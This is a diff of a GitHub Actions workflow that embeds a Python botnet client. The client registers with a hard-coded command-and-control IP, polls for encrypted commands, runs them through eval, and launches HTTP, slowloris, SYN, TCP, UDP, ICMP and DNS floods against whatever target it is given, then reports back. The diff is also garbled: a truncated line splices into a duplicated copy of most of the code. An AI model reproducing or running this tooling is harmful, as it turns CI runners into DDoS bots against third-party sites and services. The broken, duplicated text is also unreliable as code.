@@ -31,6 +31,804 @@ jobs:
           
           # ===== HARD-CODED CONFIGURATION =====
           C2_SERVER = '91.232.103.246:5000'
+          ENCRYPTION_KEY = 'ENCRYPTION_KEY_BURAYA'  # Senin encryption key'ini buraya koy
+          
+          # ====================================
+          
+          try:
+              cipher = Fernet(ENCRYPTION_KEY.encode())
+          except Exception as e:
+              print(f"ERROR: Invalid encryption key: {e}")
+              sys.exit(1)
+          
+          USER_AGENTS = [
+              'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/120.0.0.0 Safari/537.36',
+              'Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 Chrome/120.0.0.0 Safari/537.36',
+              'Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:121.0) Gecko/20100101 Firefox/121.0',
+              'Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 Chrome/120.0.0.0 Safari/537.36',
+              'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Edge/120.0.0.0 Safari/537.36'
+          ]
+          
+          agent_id = None
+          stats = {"requests_sent": 0, "errors": 0, "status": "idle"}
+          
+          def decrypt_command(encrypted_data):
+              try:
+                  decrypted = cipher.decrypt(encrypted_data.encode()).decode()
+                  return eval(decrypted)
+              except Exception as e:
+                  print(f"Decryption error: {e}")
+                  return {"type": "idle"}
+          
+          def http_flood(target, duration, rate):
+              print(f"HTTP FLOOD: {target} | {duration}s")
+              end_time = time.time() + duration
+              count = 0
+              errors = 0
+              
+              def worker():
+                  nonlocal count, errors
+                  sess = requests.Session()
+                  while time.time() < end_time:
+                      try:
+                          headers = {'User-Agent': random.choice(USER_AGENTS)}
+                          sess.get(target, headers=headers, timeout=2)
+                          count += 1
+                      except:
+                          errors += 1
+              
+              # Multi-threading for speed
+              threads = []
+              for _ in range(50):  # 50 threads
+                  t = threading.Thread(target=worker)
+                  t.start()
+                  threads.append(t)
+              
+              for t in threads:
+                  t.join()
+              
+              return count, errors
+          
+          def http_post_flood(target, duration, rate):
+              print(f"HTTP POST FLOOD: {target} | {duration}s")
+              end_time = time.time() + duration
+              count = 0
+              errors = 0
+              
+              def worker():
+                  nonlocal count, errors
+                  sess = requests.Session()
+                  payload = {'data': 'x' * 1000}
+                  while time.time() < end_time:
+                      try:
+                          headers = {'User-Agent': random.choice(USER_AGENTS)}
+                          sess.post(target, data=payload, headers=headers, timeout=2)
+                          count += 1
+                      except:
+                          errors += 1
+              
+              threads = []
+              for _ in range(50):
+                  t = threading.Thread(target=worker)
+                  t.start()
+                  threads.append(t)
+              
+              for t in threads:
+                  t.join()
+              
+              return count, errors
+          
+          def slowloris(target, duration, rate):
+              print(f"SLOWLORIS: {target} | {duration}s")
+              end_time = time.time() + duration
+              count = 0
+              errors = 0
+              
+              def worker():
+                  nonlocal count, errors
+                  try:
+                      parsed = urlparse(target)
+                      host = parsed.hostname or target
+                      port = parsed.port or 80
+                      
+                      sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                      sock.settimeout(4)
+                      sock.connect((host, port))
+                      sock.send(f"GET /?{random.randint(0,2000)} HTTP/1.1\r\n".encode())
+                      sock.send(f"Host: {host}\r\n".encode())
+                      
+                      while time.time() < end_time:
+                          try:
+                              sock.send(f"X-a: {random.randint(1,5000)}\r\n".encode())
+                              count += 1
+                              time.sleep(15)
+                          except:
+                              break
+                      sock.close()
+                  except:
+                      errors += 1
+              
+              threads = []
+              for _ in range(200):  # 200 slow connections
+                  t = threading.Thread(target=worker)
+                  t.start()
+                  threads.append(t)
+              
+              for t in threads:
+                  t.join()
+              
+              return count, errors
+          
+          def syn_flood(target, duration, rate):
+              print(f"SYN FLOOD: {target} | {duration}s")
+              end_time = time.time() + duration
+              count = 0
+              errors = 0
+              
+              def worker():
+                  nonlocal count, errors
+                  try:
+                      parsed = urlparse(target)
+                      host = parsed.hostname or target
+                      port = parsed.port or 80
+                      ip = socket.gethostbyname(host)
+                      
+                      while time.time() < end_time:
+                          try:
+                              sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                              sock.settimeout(0.5)
+                              sock.connect((ip, port))
+                              sock.close()
+                              count += 1
+                          except:
+                              errors += 1
+                  except:
+                      pass
+              
+              threads = []
+              for _ in range(100):
+                  t = threading.Thread(target=worker)
+                  t.start()
+                  threads.append(t)
+              
+              for t in threads:
+                  t.join()
+              
+              return count, errors
+          
+          def icmp_flood(target, duration, rate):
+              print(f"ICMP FLOOD: {target} | {duration}s")
+              end_time = time.time() + duration
+              count = 0
+              errors = 0
+              
+              try:
+                  parsed = urlparse(target)
+                  host = parsed.hostname or target
+                  ip = socket.gethostbyname(host)
+                  
+                  sock = socket.socket(socket.AF_INET, socket.SOCK_RAW, socket.IPPROTO_ICMP)
+                  packet = b'x' * 64
+                  
+                  while time.time() < end_time:
+                      try:
+                          sock.sendto(packet, (ip, 0))
+                          count += 1
+                      except:
+                          errors += 1
+                  sock.close()
+              except Exception as e:
+                  print(f"ICMP error (needs root): {e}")
+                  errors += 1
+              
+              return count, errors
+          
+          def tcp_flood(target, duration, rate):
+              print(f"TCP FLOOD: {target} | {duration}s")
+              end_time = time.time() + duration
+              count = 0
+              errors = 0
+              
+              def worker():
+                  nonlocal count, errors
+                  try:
+                      parsed = urlparse(target)
+                      host = parsed.hostname or target
+                      port = parsed.port or 80
+                      ip = socket.gethostbyname(host)
+                      
+                      while time.time() < end_time:
+                          try:
+                              sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                              sock.connect((ip, port))
+                              sock.send(b'X' * 1024)
+                              sock.close()
+                              count += 1
+                          except:
+                              errors += 1
+                  except:
+                      pass
+              
+              threads = []
+              for _ in range(100):
+                  t = threading.Thread(target=worker)
+                  t.start()
+                  threads.append(t)
+              
+              for t in threads:
+                  t.join()
+              
+              return count, errors
+          
+          def http_bypass(target, duration, rate):
+              print(f"HTTP BYPASS (Anti-DDoS): {target} | {duration}s")
+              end_time = time.time() + duration
+              count = 0
+              errors = 0
+              
+              def worker():
+                  nonlocal count, errors
+                  sess = requests.Session()
+                  while time.time() < end_time:
+                      try:
+                          headers = {
+                              'User-Agent': random.choice(USER_AGENTS),
+                              'Accept': '*/*',
+                              'Accept-Language': 'en-US,en;q=0.9',
+                              'Accept-Encoding': 'gzip, deflate',
+                              'Connection': 'keep-alive',
+                              'Cache-Control': 'no-cache',
+                              'Pragma': 'no-cache',
+                              'X-Forwarded-For': f"{random.randint(1,255)}.{random.randint(1,255)}.{random.randint(1,255)}.{random.randint(1,255)}"
+                          }
+                          sess.get(target + f"?rand={random.randint(1,999999)}", headers=headers, timeout=3)
+                          count += 1
+                      except:
+                          errors += 1
+              
+              threads = []
+              for _ in range(50):
+                  t = threading.Thread(target=worker)
+                  t.start()
+                  threads.append(t)
+              
+              for t in threads:
+                  t.join()
+              
+              return count, errors
+          
+          def dns_amplification(target, duration, rate):
+              print(f"DNS AMPLIFICATION: {target} | {duration}s")
+              end_time = time.time() + duration
+              count = 0
+              errors = 0
+              
+              try:
+                  parsed = urlparse(target)
+                  host = parsed.hostname or target
+                  ip = socket.gethostbyname(host)
+                  
+                  # DNS query packet (simplified)
+                  dns_servers = ['8.8.8.8', '8.8.4.4', '1.1.1.1', '1.0.0.1']
+                  sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+                  
+                  while time.time() < end_time:
+                      try:
+                          query = b'\x12\x34' + b'\x01\x00\x00\x01\x00\x00\x00\x00\x00\x00'
+                          query += b'\x03www\x06google\x03com\x00\x00\x01\x00\x01'
+                          
+                          for dns in dns_servers:
+                              sock.sendto(query, (dns, 53))
+                          count += 1
+                      except:
+                          errors += 1
+                  sock.close()
+              except Exception as e:
+                  print(f"DNS error: {e}")
+                  errors += 1
+              
+              return count, errors
+          
+          def udp_flood(target, duration, rate):
+              try:
+                  parsed = urlparse(target)
+                  host = parsed.hostname or target
+                  port = parsed.port or 80
+                  ip = socket.gethostbyname(host)
+                  
+                  print(f"UDP FLOOD: {ip}:{port} | {duration}s")
+                  
+                  sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+                  payload = random._urandom(1024)
+                  end_time = time.time() + duration
+                  count = 0
+                  errors = 0
+                  
+                  while time.time() < end_time:
+                      try:
+                          sock.sendto(payload, (ip, port))
+                          count += 1
+                          if rate > 0:
+                              time.sleep(1.0 / rate)
+                      except:
+                          errors += 1
+                  
+                  sock.close()
+                  return count, errors
+              except Exception as e:
+                  print(f"UDP error: {e}")
+                  return 0, 1
+          
+          def execute_attack(command):
+              global stats
+              target = command.get('target')
+              method = command.get('method', 'http')
+              duration = int(command.get('duration', 60))
+              rate = int(command.get('rate', 100))
+              
+              stats['status'] = 'attacking'
+              print(f"Attack started: {method.upper()} -> {target}")
+              
+              def periodic_report():
+                  while stats['status'] == 'attacking':
+                      report_stats()
+                      time.sleep(5)
+              
+              report_thread = threading.Thread(target=periodic_report, daemon=True)
+              report_thread.start()
+              
+              if method == 'http':
+                  count, errors = http_flood(target, duration, rate)
+                  stats['requests_sent'] += count
+                  stats['errors'] += errors
+              elif method == 'http-post':
+                  count, errors = http_post_flood(target, duration, rate)
+                  stats['requests_sent'] += count
+                  stats['errors'] += errors
+              elif method == 'http-bypass':
+                  count, errors = http_bypass(target, duration, rate)
+                  stats['requests_sent'] += count
+                  stats['errors'] += errors
+              elif method == 'udp':
+                  count, errors = udp_flood(target, duration, rate)
+                  stats['requests_sent'] += count
+                  stats['errors'] += errors
+              elif method == 'tcp':
+                  count, errors = tcp_flood(target, duration, rate)
+                  stats['requests_sent'] += count
+                  stats['errors'] += errors
+              elif method == 'syn':
+                  count, errors = syn_flood(target, duration, rate)
+                  stats['requests_sent'] += count
+                  stats['errors'] += errors
+              elif method == 'slowloris':
+                  count, errors = slowloris(target, duration, rate)
+                  stats['requests_sent'] += count
+                  stats['errors'] += errors
+              elif method == 'icmp':
+                  count, errors = icmp_flood(target, duration, rate)
+                  stats['requests_sent'] += count
+                  stats['errors'] += errors
+              elif method == 'dns':
+                  count, errors = dns_amplification(target, duration, rate)
+                  stats['requests_sent'] += count
+                  stats['errors'] += errors
+              elif method == 'all':
+                  # Run all methods in parallel
+                  methods = [http_flood, http_post_flood, udp_flood, tcp_flood, syn_flood]
+                  threads = []
+                  for m in methods:
+                      t = threading.Thread(target=lambda: m(target, duration, rate))
+                      t.start()
+                      threads.append(t)
+                  for t in threads:
+                      t.join()
+              
+              stats['status'] = 'idle'
+              print(f"Attack completed: {stats['requests_sent']} requests sent")
+              report_stats()
+          
+          def register_agent():
+              global agent_id
+              try:
+                  response = requests.post(
+                      f"http://{C2_SERVER}/api/register",
+                      json={},
+                      timeout=10
+                  )
+                  if response.status_code == 200:
+                      data = response.json()
+                      agent_id = data['agent_id']
+                      print(f"Registered as: {agent_id}")
+                      return True
+                  else:
+                      print(f"Registration failed: {response.status_code}")
+                      return False
+              except Exception as e:
+                  print(f"Registration error: {e}")
+                  return False
+          
+          def poll_command():
+              try:
+                  response = requests.post(
+                      f"http://{C2_SERVER}/api/poll",
+                      json={"agent_id": agent_id},
+                      timeout=10
+                  )
+                  if response.status_code == 200:
+                      data = response.json()
+                      encrypted_command = data['command']
+                      command = decrypt_command(encrypted_command)
+                      return command, None
+                  else:
+                      return {"type": "idle"}, f"HTTP {response.status_code}"
+              except requests.exceptions.ConnectionError:
+                  return None, "connection_refused"
+              except requests.exceptions.Timeout:
+                  return None, "timeout"
+              except Exception as e:
+                  return None, str(e)
+          
+          def report_stats():
+              try:
+                  requests.post(
+                      f"http://{C2_SERVER}/api/report",
+                      json={
+                          "agent_id": agent_id,
+                          "status": stats['status'],
+                          "requests_sent": stats['requests_sent'],
+                          "errors": stats['errors']
+                      },
+                      timeout=10
+                  )
+              except:
+                  pass
+          
+          def main():
+              print("=" * 60)
+              print("C2 CLIENT STARTING")
+              print("=" * 60)
+              
+              if not register_agent():
+                  print("Failed to register. Exiting.")
+                  sys.exit(1)
+              
+              print(f"Connected to C2: {C2_SERVER}")
+              print(f"Agent ID: {agent_id}")
+              print("Waiting for commands...")
+              print("=" * 60)
+              
+              attack_thread = None
+              consecutive_errors = 0
+              max_errors = 10
+              
+              while True:
+                  try:
+                      command, error = poll_command()
+                      
+                      if error:
+                          consecutive_errors += 1
+                          print(f"Error: {error} ({consecutive_errors}/{max_errors})")
+                          
+                          if consecutime:
+                      try:
+                          headers = {
+                              'User-Agent': random.choice(USER_AGENTS),
+                              'Accept': '*/*',
+                              'Accept-Language': 'en-US,en;q=0.9',
+                              'Accept-Encoding': 'gzip, deflate',
+                              'Connection': 'keep-alive',
+                              'Cache-Control': 'no-cache',
+                              'Pragma': 'no-cache',
+                              'X-Forwarded-For': f"{random.randint(1,255)}.{random.randint(1,255)}.{random.randint(1,255)}.{random.randint(1,255)}"
+                          }
+                          sess.get(target + f"?rand={random.randint(1,999999)}", headers=headers, timeout=3)
+                          count += 1
+                      except:
+                          errors += 1
+              
+              threads = []
+              for _ in range(50):
+                  t = threading.Thread(target=worker)
+                  t.start()
+                  threads.append(t)
+              
+              for t in threads:
+                  t.join()
+              
+              return count, errors
+          
+          def dns_amplification(target, duration, rate):
+              print(f"DNS AMPLIFICATION: {target} | {duration}s")
+              end_time = time.time() + duration
+              count = 0
+              errors = 0
+              
+              try:
+                  parsed = urlparse(target)
+                  host = parsed.hostname or target
+                  ip = socket.gethostbyname(host)
+                  
+                  # DNS query packet (simplified)
+                  dns_servers = ['8.8.8.8', '8.8.4.4', '1.1.1.1', '1.0.0.1']
+                  sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+                  
+                  while time.time() < end_time:
+                      try:
+                          query = b'\x12\x34' + b'\x01\x00\x00\x01\x00\x00\x00\x00\x00\x00'
+                          query += b'\x03www\x06google\x03com\x00\x00\x01\x00\x01'
+                          
+                          for dns in dns_servers:
+                              sock.sendto(query, (dns, 53))
+                          count += 1
+                      except:
+                          errors += 1
+                  sock.close()
+              except Exception as e:
+                  print(f"DNS error: {e}")
+                  errors += 1
+              
+              return count, errors
+          
+          def udp_flood(target, duration, rate):
+              try:
+                  parsed = urlparse(target)
+                  host = parsed.hostname or target
+                  port = parsed.port or 80
+                  ip = socket.gethostbyname(host)
+                  
+                  print(f"UDP FLOOD: {ip}:{port} | {duration}s")
+                  
+                  sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+                  payload = random._urandom(1024)
+                  end_time = time.time() + duration
+                  count = 0
+                  errors = 0
+                  
+                  while time.time() < end_time:
+                      try:
+                          sock.sendto(payload, (ip, port))
+                          count += 1
+                          if rate > 0:
+                              time.sleep(1.0 / rate)
+                      except:
+                          errors += 1
+                  
+                  sock.close()
+                  return count, errors
+              except Exception as e:
+                  print(f"UDP error: {e}")
+                  return 0, 1
+          
+          def execute_attack(command):
+              global stats
+              target = command.get('target')
+              method = command.get('method', 'http')
+              duration = int(command.get('duration', 60))
+              rate = int(command.get('rate', 100))
+              
+              stats['status'] = 'attacking'
+              print(f"Attack started: {method.upper()} -> {target}")
+              
+              def periodic_report():
+                  while stats['status'] == 'attacking':
+                      report_stats()
+                      time.sleep(5)
+              
+              report_thread = threading.Thread(target=periodic_report, daemon=True)
+              report_thread.start()
+              
+              if method == 'http':
+                  count, errors = http_flood(target, duration, rate)
+                  stats['requests_sent'] += count
+                  stats['errors'] += errors
+              elif method == 'http-post':
+                  count, errors = http_post_flood(target, duration, rate)
+                  stats['requests_sent'] += count
+                  stats['errors'] += errors
+              elif method == 'http-bypass':
+                  count, errors = http_bypass(target, duration, rate)
+                  stats['requests_sent'] += count
+                  stats['errors'] += errors
+              elif method == 'udp':
+                  count, errors = udp_flood(target, duration, rate)
+                  stats['requests_sent'] += count
+                  stats['errors'] += errors
+              elif method == 'tcp':
+                  count, errors = tcp_flood(target, duration, rate)
+                  stats['requests_sent'] += count
+                  stats['errors'] += errors
+              elif method == 'syn':
+                  count, errors = syn_flood(target, duration, rate)
+                  stats['requests_sent'] += count
+                  stats['errors'] += errors
+              elif method == 'slowloris':
+                  count, errors = slowloris(target, duration, rate)
+                  stats['requests_sent'] += count
+                  stats['errors'] += errors
+              elif method == 'icmp':
+                  count, errors = icmp_flood(target, duration, rate)
+                  stats['requests_sent'] += count
+                  stats['errors'] += errors
+              elif method == 'dns':
+                  count, errors = dns_amplification(target, duration, rate)
+                  stats['requests_sent'] += count
+                  stats['errors'] += errors
+              elif method == 'all':
+                  # Run all methods in parallel
+                  methods = [http_flood, http_post_flood, udp_flood, tcp_flood, syn_flood]
+                  threads = []
+                  for m in methods:
+                      t = threading.Thread(target=lambda: m(target, duration, rate))
+                      t.start()
+                      threads.append(t)
+                  for t in threads:
+                      t.join()
+              
+              stats['status'] = 'idle'
+              print(f"Attack completed: {stats['requests_sent']} requests sent")
+              report_stats()
+          
+          def register_agent():
+              global agent_id
+              try:
+                  response = requests.post(
+                      f"http://{C2_SERVER}/api/register",
+                      json={},
+                      timeout=10
+                  )
+                  if response.status_code == 200:
+                      data = response.json()
+                      agent_id = data['agent_id']
+                      print(f"Registered as: {agent_id}")
+                      return True
+                  else:
+                      print(f"Registration failed: {response.status_code}")
+                      return False
+              except Exception as e:
+                  print(f"Registration error: {e}")
+                  return False
+          
+          def poll_command():
+              try:
+                  response = requests.post(
+                      f"http://{C2_SERVER}/api/poll",
+                      json={"agent_id": agent_id},
+                      timeout=10
+                  )
+                  if response.status_code == 200:
+                      data = response.json()
+                      encrypted_command = data['command']
+                      command = decrypt_command(encrypted_command)
+                      return command, None
+                  else:
+                      return {"type": "idle"}, f"HTTP {response.status_code}"
+              except requests.exceptions.ConnectionError:
+                  return None, "connection_refused"
+              except requests.exceptions.Timeout:
+                  return None, "timeout"
+              except Exception as e:
+                  return None, str(e)
+          
+          def report_stats():
+              try:
+                  requests.post(
+                      f"http://{C2_SERVER}/api/report",
+                      json={
+                          "agent_id": agent_id,
+                          "status": stats['status'],
+                          "requests_sent": stats['requests_sent'],
+                          "errors": stats['errors']
+                      },
+                      timeout=10
+                  )
+              except:
+                  pass
+          
+          def main():
+              print("=" * 60)
+              print("C2 CLIENT STARTING")
+              print("=" * 60)
+              
+              if not register_agent():
+                  print("Failed to register. Exiting.")
+                  sys.exit(1)
+              
+              print(f"Connected to C2: {C2_SERVER}")
+              print(f"Agent ID: {agent_id}")
+              print("Waiting for commands...")
+              print("=" * 60)
+              
+              attack_thread = None
+              consecutive_errors = 0
+              max_errors = 10
+              
+              while True:
+                  try:
+                      command, error = poll_command()
+                      
+                      if error:
+                          consecutive_errors += 1
+                          print(f"Error: {error} ({consecutive_errors}/{max_errors})")
+                          
+                          if consecutive_errors >= max_errors:
+                              print("Too many errors - C2 offline. Shutting down.")
+                              break
+                          
+                          time.sleep(30)
+                          continue
+                      
+                      consecutive_errors = 0
+                      
+                      if command['type'] == 'attack':
+                          if attack_thread is None or not attack_thread.is_alive():
+                              attack_thread = threading.Thread(target=execute_attack, args=(command,))
+                              attack_thread.start()
+                      
+                      elif command['type'] == 'stop':
+                          print("Stop command received")
+                          stats['status'] = 'idle'
+                          report_stats()
+                      
+                      elif command['type'] == 'offline':
+                          print("Offline command received - shutting down")
+                          stats['status'] = 'offline'
+                          report_stats()
+                          break
+                      
+                      time.sleep(5)
+                  
+                  except KeyboardInterrupt:
+                      print("Interrupted by user")
+                      break
+                  
+                  except Exception as e:
+                      print(f"Unexpected error: {e}")
+                      consecutive_errors += 1
+                      if consecutive_errors >= max_errors:
+                          print("Too many errors. Shutting down.")
+                          break
+                      time.sleep(30)
+              
+              print("=" * 60)
+              print("Client shutting down")
+              print(f"Total requests: {stats['requests_sent']}")
+              print(f"Total errors: {stats['errors']}")
+              print("=" * 60)
+          
+          if __name__ == "__main__":
+              main()
+          ENDOFPYTHON
+  workflow_dispatch:
+
+jobs:
+  attack:
+    runs-on: ubuntu-latest
+    timeout-minutes: 360
+    
+    steps:
+      - name: Setup Python
+        uses: actions/setup-python@v4
+        with:
+          python-version: '3.11'
+      
+      - name: Install Dependencies
+        run: pip install requests cryptography --quiet
+      
+      - name: Execute C2 Client
+        run: |
+          python3 -u << 'ENDOFPYTHON'
+          import requests
+          import socket
+          import time
+          import random
+          import threading
+          import sys
+          from cryptography.fernet import Fernet
+          from urllib.parse import urlparse
+          
+          # ===== HARD-CODED CONFIGURATION =====
+          C2_SERVER = '91.232.103.246:5000'
           ENCRYPTION_KEY = 'u06u8mtMYiRii_e9nAxLHbbsaq3QWnTXN7FXkZBDrjM=' 
           
           # ====================================
